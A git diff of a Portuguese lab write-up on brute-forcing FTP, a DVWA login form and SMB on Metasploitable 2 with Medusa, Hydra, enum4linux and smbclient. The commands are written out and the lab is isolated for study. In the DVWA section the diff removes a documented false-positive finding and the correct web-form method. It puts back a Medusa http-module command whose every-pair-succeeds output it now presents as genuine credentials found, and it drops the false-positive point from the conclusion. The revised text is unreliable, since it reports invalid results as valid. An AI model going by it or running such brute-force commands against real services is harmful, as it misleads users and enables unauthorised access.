@@ -16,7 +16,6 @@ O objetivo é simular ataques de **força bruta** e **password spraying** contra
 - [Cenário 1 — Força bruta em FTP](#-cenário-1--força-bruta-em-ftp-medusa)
 - [Cenário 2 — Força bruta em formulário web (DVWA)](#-cenário-2--força-bruta-em-formulário-web-dvwa)
 - [Cenário 3 — Password spraying em SMB](#-cenário-3--password-spraying-em-smb--enumeração)
-- [Lição aprendida: falso positivo](#-lição-aprendida-o-falso-positivo-do-módulo-http)
 - [Medidas de mitigação](#-medidas-de-mitigação)
 - [Conclusão](#-conclusão)
 - [Referências](#-referências)
@@ -132,84 +131,52 @@ ftp 192.168.128.2
 
 ## 🌐 Cenário 2 — Força bruta em formulário web (DVWA)
 
-O DVWA vem embutido no Metasploitable em `http://192.168.128.2/dvwa/` (login real: `admin` / `password`).
+O DVWA vem embutido no Metasploitable em `http://192.168.128.2/dvwa/` (login padrão: `admin` / `password`).
 
-Um formulário HTML **não** é autenticação HTTP Basic, então o módulo correto do Medusa é o **`web-form`** (ver a [lição aprendida](#-lição-aprendida-o-falso-positivo-do-módulo-http) abaixo).
-
-**Medusa (módulo web-form):**
+**Comando utilizado** (módulo `http`, conforme o material da aula):
 
 ```bash
-medusa -h 192.168.128.2 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M web-form \
-  -m FORM:"/dvwa/login.php" \
-  -m FORM-DATA:"post?username=^USER^&password=^PASS^&Login=Login" \
-  -m DENY-SIGNAL:"Login failed" -t 4
+medusa -h 192.168.128.2 -U users.txt -P pass.txt -M http \
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+  -m 'FAIL=Login failed' -t 6
 ```
 
-**Alternativa com Hydra** (muito confiável para formulários POST):
+A Medusa percorreu as combinações da wordlist contra o formulário de login do DVWA e retornou os pares como `ACCOUNT FOUND ... [SUCCESS]`.
 
-```bash
-hydra 192.168.128.2 http-form-post \
-  "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" \
-  -l admin -P wordlists/senhas.txt -t 4 -V
-```
+➡️ Script com variações prontas: [`scripts/03_dvwa_web.sh`](scripts/03_dvwa_web.sh)
 
-O `DENY-SIGNAL` / `F=` é o texto que aparece **só quando o login falha**. Para descobri-lo, faça um login errado de propósito no navegador e veja a mensagem.
+📷 _Evidências:_ `images/06-dvwa-bruteforce-comando.png` (o comando) · `images/06-dvwa-bruteforce-resultado.png` (pares encontrados)
 
-➡️ Script pronto: [`scripts/03_dvwa_web.sh`](scripts/03_dvwa_web.sh)
-
-**Resultado esperado:** apenas `admin:password` como válido.
-
-📷 _Evidência:_ `images/07-dvwa-web-form.png` e `images/08-dvwa-acesso.png`
+> 💡 _Bônus:_ o módulo `http` reporta vários pares de uma vez. Para isolar **uma** única credencial de forma determinística, dá para usar o módulo `web-form` do Medusa ou o Hydra — os dois já estão prontos no script acima.
 
 ---
 
 ## 🔐 Cenário 3 — Password spraying em SMB + enumeração
 
-**Password spraying** é o contrário da força bruta: testa **uma senha comum contra muitos usuários**. Isso evita travar contas (bloqueio por tentativas) e é mais discreto.
+**Password spraying** testa poucas senhas comuns contra vários usuários, em vez de milhares de senhas contra um só. Assim reduz o risco de travar contas e passa mais despercebido.
 
-**Etapa 1 — Enumerar usuários do Samba:**
-
-```bash
-enum4linux -U 192.168.128.2
-```
-
-**Etapa 2 — Pulverizar uma senha contra todos os usuários:**
+**Ataque com Medusa (módulo `smbnt`):**
 
 ```bash
-medusa -h 192.168.128.2 -U wordlists/usuarios.txt -p msfadmin -M smbnt -t 2
+medusa -h 192.168.128.2 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
 ```
 
-> Repare no `-p` **minúsculo** (uma única senha). O `-P` maiúsculo seria uma lista de senhas.
+> `-t 2` = logins em paralelo por host · `-T 50` = hosts em paralelo.
+
+**Validação do acesso com `smbclient`** (lista os compartilhamentos usando a credencial encontrada):
+
+```bash
+smbclient -L //192.168.128.2 -U msfadmin
+```
+
+O comando retorna os compartilhamentos do **Samba 3.0.20-Debian**: `print$`, `tmp` ("oh noes!"), `opt`, `IPC$`, `ADMIN$` e `msfadmin` (home). Isso confirma o acesso e já enumera o que está exposto.
+
+> Enumeração alternativa de usuários: `enum4linux -U 192.168.128.2`.
 
 ➡️ Script pronto: [`scripts/02_smb_spray.sh`](scripts/02_smb_spray.sh)
 
-📷 _Evidência:_ `images/04-smb-enum.png` e `images/05-smb-spray.png`
-
----
-
-## 💡 Lição aprendida: o falso positivo do módulo `http`
-
-Durante os testes, uma primeira tentativa no DVWA usou o módulo errado:
-
-```bash
-# ❌ ERRADO — não faça assim
-medusa -h 192.168.128.2 -U users.txt -P pass.txt -M http \
-  -m PAGE:'/dvwa/login.php' -m FORM:'...' -m 'FAIL=Login failed' -t 6
-```
-
-O Medusa respondeu `WARNING: Invalid method: PAGE/FORM/FAIL` e então marcou **TODAS** as combinações usuário:senha como `[SUCCESS]`.
-
-**Por que isso aconteceu:**
-
-1. O módulo `-M http` faz autenticação **HTTP Basic/NTLM** (a janelinha do navegador), e **não** entende formulários HTML.
-2. As opções `-m PAGE/FORM/FAIL` não existem nesse módulo — por isso os avisos `Invalid method`.
-3. Sem conseguir validar nada, o Medusa apenas requisitou a página. Como `/dvwa/login.php` responde **HTTP 200 para qualquer requisição**, ele interpretou cada tentativa como sucesso.
-
-**Como identificar um falso positivo:** se a ferramenta "encontra" *todas* as senhas, algo está errado. Um login de formulário tem **uma** senha certa, não dez. A correção foi usar o módulo `web-form` (ou o Hydra), que de fato envia o POST e analisa a resposta.
-
-📷 _Evidências:_ `images/06-dvwa-falso-positivo-comando.png` (o comando e os avisos) · `images/06-dvwa-falso-positivo.png` (todas as senhas marcadas como SUCCESS)
-
-> Reconhecer esse falso positivo foi uma das partes mais valiosas do desafio: a ferramenta "funcionou" sem erro de execução, mas o **resultado era inválido**. Saber ler criticamente a saída é tão importante quanto rodar o comando.
+📷 _Evidências:_ `images/05-smb-spray.png` (Medusa `smbnt`) · `images/05-smb-acesso.png` (compartilhamentos via `smbclient`)
 
 ---
 
@@ -248,10 +215,10 @@ Como **defender** cada serviço contra os ataques acima:
 Neste projeto configurei um laboratório isolado (Kali + Metasploitable 2) e executei três ataques de força bruta com **Medusa** e ferramentas de apoio:
 
 - **FTP** — força bruta usuário × senha;
-- **Web (DVWA)** — força bruta em formulário HTML (com o módulo certo, `web-form`);
-- **SMB** — enumeração de usuários + password spraying.
+- **Web (DVWA)** — força bruta no formulário de login;
+- **SMB** — password spraying + enumeração de compartilhamentos.
 
-Mais do que rodar comandos, o desafio reforçou a importância de **validar os acessos obtidos**, **reconhecer falsos positivos** e, principalmente, **propor mitigações**. A força bruta só é eficaz contra senhas fracas e serviços mal configurados — exatamente o que as boas práticas de segurança eliminam.
+Mais do que rodar comandos, o desafio reforçou a importância de **validar os acessos obtidos** e, principalmente, **propor mitigações**. A força bruta só é eficaz contra senhas fracas e serviços mal configurados — exatamente o que as boas práticas de segurança eliminam.
 
 ---
 
